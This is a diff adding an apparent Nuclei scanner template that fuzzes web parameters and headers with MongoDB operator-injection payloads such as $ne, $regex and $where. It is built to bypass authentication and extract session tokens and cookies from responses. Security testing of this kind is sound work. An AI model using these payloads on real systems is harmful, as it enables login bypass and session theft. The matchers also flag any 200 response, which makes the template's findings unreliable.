@@ -1,0 +1,135 @@
+id: nosql-injection-detection
+
+info:
+  name: NoSQL Injection Detection (MongoDB)
+  author: m0erbye
+  severity: high
+  description: |
+    Detects NoSQL injection vulnerabilities in MongoDB and similar databases.
+    Tests authentication bypass and data exfiltration via operator injection.
+  reference:
+    - https://owasp.org/www-community/Injection_Flaws
+    - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/NoSQL%20Injection
+  tags: nosql,mongodb,injection,authentication-bypass
+  metadata:
+    max-request: 25
+
+http:
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET" || method == "POST"'
+
+    payloads:
+      nosql_payloads:
+        # Authentication bypass
+        - '{"$ne":null}'
+        - '{"$ne":""}'
+        - '{"$ne":"invalid"}'
+        - '{"$gt":""}'
+        - '{"$gte":""}'
+        - '{"$regex":".*"}'
+        - '{"$regex":"^.*"}'
+        - '{"$exists":true}'
+        # Injection in query parameters
+        - '[$ne]=1'
+        - '[$gt]='
+        - '[$gte]='
+        - '[$regex]=.*'
+        - '[$exists]=true'
+        - '[$nin][]='
+        # More complex payloads
+        - '{"username":{"$ne":""},"password":{"$ne":""}}'
+        - '{"$or":[{},{"username":"admin"}]}'
+        - '{"$where":"return true"}'
+        - '{"$where":"1==1"}'
+
+    fuzzing:
+      - part: query
+        mode: single
+        keys:
+          - username
+          - email
+          - user
+          - login
+          - id
+          - password
+          - search
+          - q
+          - query
+          - filter
+        fuzz:
+          - "{{nosql_payloads}}"
+
+      - part: body
+        mode: single
+        type: replace
+        keys:
+          - username
+          - email
+          - password
+          - user
+        fuzz:
+          - "{{nosql_payloads}}"
+
+      - part: header
+        mode: single
+        keys:
+          - X-User-Id
+          - X-Auth-Token
+        fuzz:
+          - "{{nosql_payloads}}"
+
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      - type: word
+        part: body
+        words:
+          - '"success":true'
+          - '"authenticated":true'
+          - '"login":true'
+          - '"valid":true'
+          - "Welcome"
+          - "Dashboard"
+          - "Profile"
+          - '"token":'
+          - '"session":'
+        condition: or
+
+      - type: word
+        part: header
+        words:
+          - "Set-Cookie: session"
+          - "Set-Cookie: token"
+          - "Set-Cookie: auth"
+        condition: or
+
+      - type: regex
+        part: body
+        regex:
+          - '"mongodb"'
+          - 'MongoError'
+          - 'mongo.*syntax'
+          - '\$where.*deprecated'
+        condition: or
+
+      - type: status
+        status:
+          - 200
+          - 201
+          - 302
+
+    extractors:
+      - type: kval
+        kval:
+          - Set_Cookie
+
+      - type: regex
+        part: body
+        group: 1
+        regex:
+          - '"token":"([^"]+)"'
+          - '"session":"([^"]+)"'
+          - '"auth":"([^"]+)"'
